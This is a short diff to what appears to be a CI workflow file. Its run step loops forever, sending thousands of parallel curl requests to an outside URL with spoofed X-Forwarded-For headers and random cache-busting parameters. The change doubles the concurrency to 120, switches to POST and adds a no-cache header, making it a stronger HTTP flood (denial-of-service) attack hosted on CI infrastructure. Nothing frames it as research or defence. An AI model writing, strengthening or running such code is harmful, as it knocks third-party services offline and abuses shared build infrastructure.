@@ -12,5 +12,5 @@ jobs:
       - run: |
           export U="https://cloud-arb.top/t2tt8/"
           while true; do
-            seq 1 6000 | xargs -P 60 -n 1 sh -c 'curl -sk -o /dev/null -m 10 -H "X-Forwarded-For: 1.$RANDOM.$RANDOM.1" "$U?cb=$1$RANDOM"' _ || true
+            seq 1 6000 | xargs -P 120 -n 1 sh -c 'curl -sk -o /dev/null -m 10 -X POST -H "X-Forwarded-For: 1.$RANDOM.$RANDOM.1" -H "Cache-Control: no-cache" "$U?cb=$1$RANDOM"' _ || true
           done
